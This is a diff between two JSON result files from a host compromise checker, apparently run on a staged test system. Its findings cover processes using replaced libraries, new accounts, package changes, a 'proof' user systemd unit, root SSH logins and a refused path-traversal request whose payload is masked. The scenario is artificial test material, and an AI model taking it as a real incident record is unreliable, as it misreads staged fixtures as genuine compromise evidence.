-   "check": "process.injected",
-   "variant": "replaced",
-   "band": "low",
-   "category": "hygiene",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": null,
-   "title": "A process still uses replaced system libraries (restart it after the update)",
-   "from_host": {
-    "summary": "dbus-broker (pid 280): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libaudit.so.1.0.0 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libcap-ng.so.0.0.0 (deleted), /usr/lib/libm.so.6 (deleted)",
-    "entities": [
-     "program:dbus-broker",
-     "pid:280",
-     "exe:/usr/bin/dbus-broker"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "running process",
-      "text": "pid=280 ppid=279 comm=dbus-broker exe=/usr/bin/dbus-broker cmdline=dbus-broker --log 10 --controller 9 --machine-id 835b0a189ae94ce385af8af9c1af29a2 --max-bytes 536870912 --max-fds 4096 --max-matches 16384 --audit uids=[81, 81, 81, 81] start_time=2026-12-18T06:59:12.480000+00:00 cwd=/"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": "2026-12-18T06:59:12.480000+00:00",
-    "last_seen": "2026-12-18T06:59:12.480000+00:00"
-   }
-  },
-  {
-   "id": "F-66",
-   "check": "process.injected",
-   "variant": "replaced",
-   "band": "low",
-   "category": "hygiene",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": null,
-   "title": "A process still uses replaced system libraries (restart it after the update)",
-   "from_host": {
-    "summary": "dbus-broker-lau (pid 279): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libaudit.so.1.0.0 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libcap-ng.so.0.0.0 (deleted), /usr/lib/libexpat.so.1.13.1 (deleted)",
-    "entities": [
-     "program:dbus-broker-lau",
-     "pid:279",
-     "exe:/usr/bin/dbus-broker-launch"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "running process",
-      "text": "pid=279 ppid=1 comm=dbus-broker-lau exe=/usr/bin/dbus-broker-launch cmdline=/usr/bin/dbus-broker-launch --scope system --audit uids=[81, 81, 81, 81] start_time=2026-12-18T06:59:12.450000+00:00 cwd=/"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": "2026-12-18T06:59:12.450000+00:00",
-    "last_seen": "2026-12-18T06:59:12.450000+00:00"
-   }
-  },
-  {
-   "id": "F-67",
-   "check": "process.injected",
-   "variant": "replaced",
-   "band": "low",
-   "category": "hygiene",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": null,
-   "title": "A process still uses replaced system libraries (restart it after the update)",
-   "from_host": {
-    "summary": "gpg-agent (pid 427): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libgcrypt.so.20.8.9 (deleted), /usr/lib/libgpg-error.so.0.42.1 (deleted)",
-    "entities": [
-     "program:gpg-agent",
-     "pid:427",
-     "exe:/usr/bin/gpg-agent"
-    ],
-    "entities_complete": true,
-    "excerpts": [
-     {
-      "where": "running process",
-      "text": "pid=427 ppid=1 comm=gpg-agent exe=/usr/bin/gpg-agent cmdline=gpg-agent --homedir /etc/pacman.d/gnupg --use-standard-socket --daemon uids=[0, 0, 0, 0] start_time=2026-12-18T06:59:24.390000+00:00 cwd=/"
-     }
-    ],
-    "uncertain": null,
-    "first_seen": "2026-12-18T06:59:24.390000+00:00",
-    "last_seen": "2026-12-18T06:59:24.390000+00:00"
+    "first_seen": "2026-12-20T17:08:39.290000+00:00",
+    "last_seen": "2026-12-20T17:08:39.290000+00:00"
    }
   },
   {
    "id": "F-68",
-   "check": "process.injected",
+   "check": "process.executable",
    "variant": "replaced",
    "band": "low",
    "category": "hygiene",
    "new": false,
    "contribution": 0.0,
    "suppressed_by": null,
-   "title": "A process still uses replaced system libraries (restart it after the update)",
+   "title": "A process still running a replaced program (restart it after the update)",
    "from_host": {
-    "summary": "systemd (pid 1): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libaudit.so.1.0.0 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libcap-ng.so.0.0.0 (deleted), /usr/lib/libcrypto.so.4 (deleted)",
+    "summary": "systemd-logind (pid 278): /usr/lib/systemd/systemd-logind (deleted)",
     "entities": [
-     "program:systemd",
-     "pid:1",
-     "exe:/usr/lib/systemd/systemd"
+     "program:systemd-logind",
+     "pid:278",
+     "exe:/usr/lib/systemd/systemd-logind (deleted)"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=1 ppid=0 comm=systemd exe=/usr/lib/systemd/systemd cmdline=/usr/lib/systemd/systemd --switched-root --system --deserialize=56 uids=[0, 0, 0, 0] start_time=2026-12-18T06:59:05.150000+00:00 cwd=/"
+      "text": "pid=278 ppid=1 comm=systemd-logind exe=/usr/lib/systemd/systemd-logind (deleted) cmdline=/usr/lib/systemd/systemd-logind uids=[0, 0, 0, 0] start_time=2026-12-20T17:08:33.700000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:05.150000+00:00",
-    "last_seen": "2026-12-18T06:59:05.150000+00:00"
+    "first_seen": "2026-12-20T17:08:33.700000+00:00",
+    "last_seen": "2026-12-20T17:08:33.700000+00:00"
    }
   },
   {
    "id": "F-69",
-   "check": "process.injected",
+   "check": "process.executable",
    "variant": "replaced",
    "band": "low",
    "category": "hygiene",
    "new": false,
    "contribution": 0.0,
    "suppressed_by": null,
-   "title": "A process still uses replaced system libraries (restart it after the update)",
+   "title": "A process still running a replaced program (restart it after the update)",
    "from_host": {
-    "summary": "systemd-journal (pid 213): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libzstd.so.1.5.7 (deleted)",
+    "summary": "systemd-network (pid 297): /usr/lib/systemd/systemd-networkd (deleted)",
     "entities": [
-     "program:systemd-journal",
-     "pid:213",
-     "exe:/usr/lib/systemd/systemd-journald"
+     "program:systemd-network",
+     "pid:297",
+     "exe:/usr/lib/systemd/systemd-networkd (deleted)"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=213 ppid=1 comm=systemd-journal exe=/usr/lib/systemd/systemd-journald cmdline=/usr/lib/systemd/systemd-journald uids=[0, 0, 0, 0] start_time=2026-12-18T06:59:10.480000+00:00 cwd=/"
+      "text": "pid=297 ppid=1 comm=systemd-network exe=/usr/lib/systemd/systemd-networkd (deleted) cmdline=/usr/lib/systemd/systemd-networkd uids=[977, 977, 977, 977] start_time=2026-12-20T17:08:37.700000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:10.480000+00:00",
-    "last_seen": "2026-12-18T06:59:10.480000+00:00"
+    "first_seen": "2026-12-20T17:08:37.700000+00:00",
+    "last_seen": "2026-12-20T17:08:37.700000+00:00"
    }
   },
   {
@@ -2096,22 +2107,22 @@
    "suppressed_by": null,
    "title": "A process still uses replaced system libraries (restart it after the update)",
    "from_host": {
-    "summary": "systemd-logind (pid 283): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted)",
+    "summary": "(sd-pam) (pid 349): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libaudit.so.1.0.0 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libcap-ng.so.0.0.0 (deleted), /usr/lib/libgssapi_krb5.so.2.2 (deleted)",
     "entities": [
-     "program:systemd-logind",
-     "pid:283",
-     "exe:/usr/lib/systemd/systemd-logind"
+     "program:(sd-pam)",
+     "pid:349",
+     "exe:/usr/lib/systemd/systemd-executor (deleted)"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=283 ppid=1 comm=systemd-logind exe=/usr/lib/systemd/systemd-logind cmdline=/usr/lib/systemd/systemd-logind uids=[0, 0, 0, 0] start_time=2026-12-18T06:59:12.520000+00:00 cwd=/"
+      "text": "pid=349 ppid=347 comm=(sd-pam) exe=/usr/lib/systemd/systemd-executor (deleted) cmdline=(sd-pam) uids=[0, 0, 0, 0] start_time=2026-12-20T17:08:39.290000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:12.520000+00:00",
-    "last_seen": "2026-12-18T06:59:12.520000+00:00"
+    "first_seen": "2026-12-20T17:08:39.290000+00:00",
+    "last_seen": "2026-12-20T17:08:39.290000+00:00"
    }
   },
   {
@@ -2125,22 +2136,22 @@
    "suppressed_by": null,
    "title": "A process still uses replaced system libraries (restart it after the update)",
    "from_host": {
-    "summary": "systemd-network (pid 300): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libzstd.so.1.5.7 (deleted)",
+    "summary": "agetty (pid 333): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libsystemd.so.0.45.0 (deleted)",
     "entities": [
-     "program:systemd-network",
-     "pid:300",
-     "exe:/usr/lib/systemd/systemd-networkd"
+     "program:agetty",
+     "pid:333",
+     "exe:/usr/bin/agetty"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=300 ppid=1 comm=systemd-network exe=/usr/lib/systemd/systemd-networkd cmdline=/usr/lib/systemd/systemd-networkd uids=[977, 977, 977, 977] start_time=2026-12-18T06:59:17.230000+00:00 cwd=/"
+      "text": "pid=333 ppid=1 comm=agetty exe=/usr/bin/agetty cmdline=/usr/bin/agetty --noreset --noclear - linux uids=[0, 0, 0, 0] start_time=2026-12-20T17:08:38.580000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:17.230000+00:00",
-    "last_seen": "2026-12-18T06:59:17.230000+00:00"
+    "first_seen": "2026-12-20T17:08:38.580000+00:00",
+    "last_seen": "2026-12-20T17:08:38.580000+00:00"
    }
   },
   {
@@ -2154,22 +2165,22 @@
    "suppressed_by": null,
    "title": "A process still uses replaced system libraries (restart it after the update)",
    "from_host": {
-    "summary": "systemd-resolve (pid 210): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libunistring.so.5.2.1 (deleted)",
+    "summary": "agetty (pid 334): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libsystemd.so.0.45.0 (deleted)",
     "entities": [
-     "program:systemd-resolve",
-     "pid:210",
-     "exe:/usr/lib/systemd/systemd-resolved"
+     "program:agetty",
+     "pid:334",
+     "exe:/usr/bin/agetty"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=210 ppid=1 comm=systemd-resolve exe=/usr/lib/systemd/systemd-resolved cmdline=/usr/lib/systemd/systemd-resolved uids=[974, 974, 974, 974] start_time=2026-12-18T06:59:10.320000+00:00 cwd=/"
+      "text": "pid=334 ppid=1 comm=agetty exe=/usr/bin/agetty cmdline=/usr/bin/agetty --noreset --noclear --keep-baud 115200,57600,38400,9600 - vt220 uids=[0, 0, 0, 0] start_time=2026-12-20T17:08:38.590000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:10.320000+00:00",
-    "last_seen": "2026-12-18T06:59:10.320000+00:00"
+    "first_seen": "2026-12-20T17:08:38.590000+00:00",
+    "last_seen": "2026-12-20T17:08:38.590000+00:00"
    }
   },
   {
@@ -2183,22 +2194,22 @@
    "suppressed_by": null,
    "title": "A process still uses replaced system libraries (restart it after the update)",
    "from_host": {
-    "summary": "systemd-timesyn (pid 216): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libm.so.6 (deleted)",
+    "summary": "dbus-broker (pid 274): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libaudit.so.1.0.0 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libcap-ng.so.0.0.0 (deleted), /usr/lib/libm.so.6 (deleted)",
     "entities": [
-     "program:systemd-timesyn",
-     "pid:216",
-     "exe:/usr/lib/systemd/systemd-timesyncd"
+     "program:dbus-broker",
+     "pid:274",
+     "exe:/usr/bin/dbus-broker"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=216 ppid=1 comm=systemd-timesyn exe=/usr/lib/systemd/systemd-timesyncd cmdline=/usr/lib/systemd/systemd-timesyncd uids=[973, 973, 973, 973] start_time=2026-12-18T06:59:10.510000+00:00 cwd=/"
+      "text": "pid=274 ppid=270 comm=dbus-broker exe=/usr/bin/dbus-broker cmdline=dbus-broker --log 10 --controller 9 --machine-id 13e2a65932b64e75b2aae508c50136a5 --max-bytes 536870912 --max-fds 4096 --max-matches 16384 --audit uids=[81, 81, 81, 81] start_time=2026-12-20T17:08:33.620000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:10.510000+00:00",
-    "last_seen": "2026-12-18T06:59:10.510000+00:00"
+    "first_seen": "2026-12-20T17:08:33.620000+00:00",
+    "last_seen": "2026-12-20T17:08:33.620000+00:00"
    }
   },
   {
@@ -2212,22 +2223,22 @@
    "suppressed_by": null,
    "title": "A process still uses replaced system libraries (restart it after the update)",
    "from_host": {
-    "summary": "systemd-udevd (pid 214): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libcrypto.so.4 (deleted), /usr/lib/liblzma.so.5.8.4 (deleted), /usr/lib/libm.so.6 (deleted)",
+    "summary": "dbus-broker-lau (pid 270): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libaudit.so.1.0.0 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libcap-ng.so.0.0.0 (deleted), /usr/lib/libexpat.so.1.13.1 (deleted)",
     "entities": [
-     "program:systemd-udevd",
-     "pid:214",
-     "exe:/usr/bin/udevadm"
+     "program:dbus-broker-lau",
+     "pid:270",
+     "exe:/usr/bin/dbus-broker-launch"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=214 ppid=1 comm=systemd-udevd exe=/usr/bin/udevadm cmdline=/usr/lib/systemd/systemd-udevd uids=[0, 0, 0, 0] start_time=2026-12-18T06:59:10.480000+00:00 cwd=/"
+      "text": "pid=270 ppid=1 comm=dbus-broker-lau exe=/usr/bin/dbus-broker-launch cmdline=/usr/bin/dbus-broker-launch --scope system --audit uids=[81, 81, 81, 81] start_time=2026-12-20T17:08:33.540000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:10.480000+00:00",
-    "last_seen": "2026-12-18T06:59:10.480000+00:00"
+    "first_seen": "2026-12-20T17:08:33.540000+00:00",
+    "last_seen": "2026-12-20T17:08:33.540000+00:00"
    }
   },
   {
@@ -2241,26 +2252,84 @@
    "suppressed_by": null,
    "title": "A process still uses replaced system libraries (restart it after the update)",
    "from_host": {
-    "summary": "systemd-userdbd (pid 203): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted)",
+    "summary": "gpg-agent (pid 422): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libgcrypt.so.20.8.9 (deleted), /usr/lib/libgpg-error.so.0.42.1 (deleted)",
     "entities": [
-     "program:systemd-userdbd",
-     "pid:203",
-     "exe:/usr/lib/systemd/systemd-userdbd"
+     "program:gpg-agent",
+     "pid:422",
+     "exe:/usr/bin/gpg-agent"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "running process",
-      "text": "pid=203 ppid=1 comm=systemd-userdbd exe=/usr/lib/systemd/systemd-userdbd cmdline=/usr/lib/systemd/systemd-userdbd uids=[0, 0, 0, 0] start_time=2026-12-18T06:59:10.140000+00:00 cwd=/"
+      "text": "pid=422 ppid=1 comm=gpg-agent exe=/usr/bin/gpg-agent cmdline=gpg-agent --homedir /etc/pacman.d/gnupg --use-standard-socket --daemon uids=[0, 0, 0, 0] start_time=2026-12-20T17:08:42.950000+00:00 cwd=/"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:10.140000+00:00",
-    "last_seen": "2026-12-18T06:59:10.140000+00:00"
+    "first_seen": "2026-12-20T17:08:42.950000+00:00",
+    "last_seen": "2026-12-20T17:08:42.950000+00:00"
    }
   },
   {
    "id": "F-76",
+   "check": "process.injected",
+   "variant": "replaced",
+   "band": "low",
+   "category": "hygiene",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A process still uses replaced system libraries (restart it after the update)",
+   "from_host": {
+    "summary": "systemd-logind (pid 278): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/systemd/libsystemd-shared-262.2-1.so (deleted), /usr/lib/systemd/systemd-logind (deleted)",
+    "entities": [
+     "program:systemd-logind",
+     "pid:278",
+     "exe:/usr/lib/systemd/systemd-logind (deleted)"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "running process",
+      "text": "pid=278 ppid=1 comm=systemd-logind exe=/usr/lib/systemd/systemd-logind (deleted) cmdline=/usr/lib/systemd/systemd-logind uids=[0, 0, 0, 0] start_time=2026-12-20T17:08:33.700000+00:00 cwd=/"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T17:08:33.700000+00:00",
+    "last_seen": "2026-12-20T17:08:33.700000+00:00"
+   }
+  },
+  {
+   "id": "F-77",
+   "check": "process.injected",
+   "variant": "replaced",
+   "band": "low",
+   "category": "hygiene",
+   "new": false,
+   "contribution": 0.0,
+   "suppressed_by": null,
+   "title": "A process still uses replaced system libraries (restart it after the update)",
+   "from_host": {
+    "summary": "systemd-network (pid 297): /usr/lib/ld-linux-x86-64.so.2 (deleted), /usr/lib/libc.so.6 (deleted), /usr/lib/libsystemd.so.0.45.0 (deleted), /usr/lib/libzstd.so.1.5.7 (deleted), /usr/lib/systemd/libsystemd-shared-262.2-1.so (deleted)",
+    "entities": [
+     "program:systemd-network",
+     "pid:297",
+     "exe:/usr/lib/systemd/systemd-networkd (deleted)"
+    ],
+    "entities_complete": true,
+    "excerpts": [
+     {
+      "where": "running process",
+      "text": "pid=297 ppid=1 comm=systemd-network exe=/usr/lib/systemd/systemd-networkd (deleted) cmdline=/usr/lib/systemd/systemd-networkd uids=[977, 977, 977, 977] start_time=2026-12-20T17:08:37.700000+00:00 cwd=/"
+     }
+    ],
+    "uncertain": null,
+    "first_seen": "2026-12-20T17:08:37.700000+00:00",
+    "last_seen": "2026-12-20T17:08:37.700000+00:00"
+   }
+  },
+  {
+   "id": "F-78",
    "check": "account.log_changes",
    "variant": "group_created",
    "band": "info",
@@ -2277,18 +2346,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T06:59:51",
+      "when": "2026-12-20T17:09:23",
       "where": "auth_journal",
       "text": "new group: name=compromise-checker, GID=968"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:51.648130+00:00",
-    "last_seen": "2026-12-18T06:59:51.648130+00:00"
+    "first_seen": "2026-12-20T17:09:23.311567+00:00",
+    "last_seen": "2026-12-20T17:09:23.311567+00:00"
    }
   },
   {
-   "id": "F-79",
+   "id": "F-81",
    "check": "package.changed",
    "variant": "lists",
    "band": "info",
@@ -2304,23 +2373,23 @@
     "excerpts": [
      {
       "where": "checksum_store, since the baseline",
-      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1: ctime=2026-12-18T07:02:12.374165+00:00 gid=0 inode=136305 mode=0755 mtime=2026-12-18T07:02:12.374165+00:00 nlink=2 size=4096 type=d uid=0"
+      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1: ctime=2026-12-20T17:12:00.944415+00:00 gid=0 inode=136349 mode=0755 mtime=2026-12-20T17:12:00.944415+00:00 nlink=2 size=4096 type=d uid=0"
      },
      {
       "where": "checksum_store, since the baseline",
-      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/desc: ctime=2026-12-18T07:02:12.374165+00:00 gid=0 inode=136328 mode=0644 mtime=2026-12-18T07:02:12.374165+00:00 nlink=1 sha256=8e77333ce34484d321fe1eb5865eb27c190de740688c669cf703806cd7a52cb4 size=380 type=- uid=0"
+      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/desc: ctime=2026-12-20T17:12:00.944415+00:00 gid=0 inode=136372 mode=0644 mtime=2026-12-20T17:12:00.944415+00:00 nlink=1 sha256=64a47d56fb5f3cb42f3c1246f3348e35a940af4fd8d1e86bd85d17fe8931474e size=380 type=- uid=0"
      },
      {
       "where": "checksum_store, since the baseline",
-      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/files: ctime=2026-12-18T07:02:12.374201+00:00 gid=0 inode=136329 mode=0644 mtime=2026-12-18T07:02:12.374201+00:00 nlink=1 sha256=406e97f77e549b67092bb37feb0b0d3c72bde6e9cc13fafa892cf60e106b3f8a size=1101 type=- uid=0"
+      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/files: ctime=2026-12-20T17:12:00.944454+00:00 gid=0 inode=136373 mode=0644 mtime=2026-12-20T17:12:00.944454+00:00 nlink=1 sha256=406e97f77e549b67092bb37feb0b0d3c72bde6e9cc13fafa892cf60e106b3f8a size=1101 type=- uid=0"
      },
      {
       "where": "checksum_store, since the baseline",
-      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/mtree: ctime=2026-12-18T07:02:12.363785+00:00 gid=0 inode=136310 mode=0644 mtime=2026-08-25T16:47:47+00:00 nlink=1 sha256=5b881ea5e8c08f522aa878ec65e52c43bdceb0ec1d93ac29f8ff751743c76b08 size=1579 type=- uid=0"
+      "text": "added: /var/lib/pacman/local/lua54-5.4.9-1/mtree: ctime=2026-12-20T17:12:00.930132+00:00 gid=0 inode=136354 mode=0644 mtime=2026-08-25T16:47:47+00:00 nlink=1 sha256=5b881ea5e8c08f522aa878ec65e52c43bdceb0ec1d93ac29f8ff751743c76b08 size=1579 type=- uid=0"
      },
      {
       "where": "checksum_store, since the baseline",
-      "text": "added: /var/lib/pacman/local/nmap-7.993-2: ctime=2026-12-18T07:02:12.638631+00:00 gid=0 inode=136330 mode=0755 mtime=2026-12-18T07:02:12.638631+00:00 nlink=2 size=4096 type=d uid=0"
+      "text": "added: /var/lib/pacman/local/nmap-7.993-2: ctime=2026-12-20T17:12:01.281142+00:00 gid=0 inode=136374 mode=0755 mtime=2026-12-20T17:12:01.281142+00:00 nlink=2 size=4096 type=d uid=0"
      },
      {
       "text": "… and 4 more"
@@ -2332,7 +2401,7 @@
    }
   },
   {
-   "id": "F-80",
+   "id": "F-82",
    "check": "persistence.homes",
    "variant": "unit",
    "band": "info",
@@ -2342,15 +2411,15 @@
    "suppressed_by": null,
    "title": "A user's own systemd unit",
    "from_host": {
-    "summary": "/home/USER-3-0000/.config/systemd/user/proof.service",
+    "summary": "/home/USER-4-0000/.config/systemd/user/proof.service",
     "entities": [
-     "path:/home/USER-3-0000/.config/systemd/user/proof.service"
+     "path:/home/USER-4-0000/.config/systemd/user/proof.service"
     ],
     "entities_complete": true,
     "excerpts": [
      {
       "where": "systemd",
-      "text": "/home/USER-3-0000/.config/systemd/user/proof.service: accounts=['USER-3-0000'] ctime=2026-12-18T06:59:52.312686+00:00 gid=0 home=/home/USER-3-0000 inode=136254 mode=0644 mtime=2026-12-18T06:59:52.312686+00:00 nlink=1 record=file sha256=e60d856a4702104ded06244a7ff06f71e2cc2aacc378e7fbba20762a507d56fd size=34 type=- uid=0"
+      "text": "/home/USER-4-0000/.config/systemd/user/proof.service: accounts=['USER-4-0000'] ctime=2026-12-20T17:09:24.195348+00:00 gid=0 home=/home/USER-4-0000 inode=136301 mode=0644 mtime=2026-12-20T17:09:24.195348+00:00 nlink=1 record=file sha256=e60d856a4702104ded06244a7ff06f71e2cc2aacc378e7fbba20762a507d56fd size=34 type=- uid=0"
      }
     ],
     "uncertain": null,
@@ -2359,7 +2428,7 @@
    }
   },
   {
-   "id": "F-81",
+   "id": "F-83",
    "check": "web.exploit",
    "variant": "refused",
    "band": "info",
@@ -2376,18 +2445,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T07:00:01",
+      "when": "2026-12-20T17:09:33",
       "where": "web_logs:/var/log/nginx/access.log",
-      "text": "127.0.0.1 - - [18/Dec/2026:07:00:01 +0000] \"GET /x?f=[MASKED:exploit:traversal] HTTP/1.1\" 404 153 \"https://ref.example/[MASKED:referrer]\" \"curl/8.24.0\""
+      "text": "127.0.0.1 - - [20/Dec/2026:17:09:33 +0000] \"GET /x?f=[MASKED:exploit:traversal] HTTP/1.1\" 404 153 \"https://ref.example/[MASKED:referrer]\" \"curl/8.24.0\""
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T07:00:01.015583+00:00",
-    "last_seen": "2026-12-18T07:00:01.015583+00:00"
+    "first_seen": "2026-12-20T17:09:33.015281+00:00",
+    "last_seen": "2026-12-20T17:09:33.015281+00:00"
    }
   },
   {
-   "id": "F-82",
+   "id": "F-84",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2415,7 +2484,7 @@
    }
   },
   {
-   "id": "F-83",
+   "id": "F-85",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2443,7 +2512,7 @@
    }
   },
   {
-   "id": "F-84",
+   "id": "F-86",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2471,7 +2540,7 @@
    }
   },
   {
-   "id": "F-85",
+   "id": "F-87",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2499,7 +2568,7 @@
    }
   },
   {
-   "id": "F-86",
+   "id": "F-88",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2527,7 +2596,7 @@
    }
   },
   {
-   "id": "F-87",
+   "id": "F-89",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2555,7 +2624,7 @@
    }
   },
   {
-   "id": "F-88",
+   "id": "F-90",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2583,7 +2652,7 @@
    }
   },
   {
-   "id": "F-89",
+   "id": "F-91",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2611,7 +2680,7 @@
    }
   },
   {
-   "id": "F-90",
+   "id": "F-92",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2639,7 +2708,7 @@
    }
   },
   {
-   "id": "F-91",
+   "id": "F-93",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2667,7 +2736,7 @@
    }
   },
   {
-   "id": "F-92",
+   "id": "F-94",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2695,7 +2764,7 @@
    }
   },
   {
-   "id": "F-93",
+   "id": "F-95",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2723,7 +2792,7 @@
    }
   },
   {
-   "id": "F-94",
+   "id": "F-96",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2751,7 +2820,7 @@
    }
   },
   {
-   "id": "F-95",
+   "id": "F-97",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2779,7 +2848,7 @@
    }
   },
   {
-   "id": "F-96",
+   "id": "F-98",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2807,7 +2876,7 @@
    }
   },
   {
-   "id": "F-97",
+   "id": "F-99",
    "check": "package.changed",
    "variant": "config",
    "band": "info",
@@ -2835,7 +2904,7 @@
    }
   },
   {
-   "id": "F-51",
+   "id": "F-53",
    "check": "ssh.login",
    "variant": "root_login",
    "band": "medium",
@@ -2853,18 +2922,18 @@
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T07:02:06",
+      "when": "2026-12-20T17:11:54",
       "where": "auth_journal",
-      "text": "Accepted publickey for root from 127.0.0.1 port 34462 ssh2: ED25519 KEY-2-0000"
+      "text": "Accepted publickey for root from 127.0.0.1 port 36166 ssh2: ED25519 KEY-3-0000"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T07:02:06.183858+00:00",
-    "last_seen": "2026-12-18T07:02:06.183858+00:00"
+    "first_seen": "2026-12-20T17:11:54.775962+00:00",
+    "last_seen": "2026-12-20T17:11:54.775962+00:00"
    }
   },
   {
-   "id": "F-52",
+   "id": "F-54",
    "check": "ssh.login",
    "variant": "root_login",
    "band": "medium",
@@ -2874,54 +2943,26 @@
    "suppressed_by": "proof-root-login",
    "title": "A direct root login over SSH",
    "from_host": {
-    "summary": "root from IP-2-0000 (publickey)",
+    "summary": "root from IP-4-0000 (publickey)",
     "entities": [
      "account:root",
-     "address:IP-2-0000"
+     "address:IP-4-0000"
     ],
     "entities_complete": true,
     "excerpts": [
      {
-      "when": "2026-12-18T06:59:20",
+      "when": "2026-12-20T17:08:38",
       "where": "auth_journal",
-      "text": "Accepted publickey for root from IP-2-0000 port 28504 ssh2: ED25519 KEY-4-0000"
+      "text": "Accepted publickey for root from IP-4-0000 port 28041 ssh2: ED25519 KEY-4-0000"
      }
     ],
     "uncertain": null,
-    "first_seen": "2026-12-18T06:59:20.727887+00:00",
-    "last_seen": "2026-12-18T06:59:20.727887+00:00"
+    "first_seen": "2026-12-20T17:08:38.005185+00:00",
+    "last_seen": "2026-12-20T17:08:38.005185+00:00"
    }
   },
   {
-   "id": "F-77",
-   "check": "account.log_changes",
-   "variant": "created",
-   "band": "info",
-   "category": "compromise indicator",
-   "new": false,
-   "contribution": 0.0,
-   "suppressed_by": "proof-USER-3-0000-account",
-   "title": "An account or group was changed (from the logs)",
-   "from_host": {
-    "summary": "created: USER-3-0000 UID 1001 (before the baseline)",
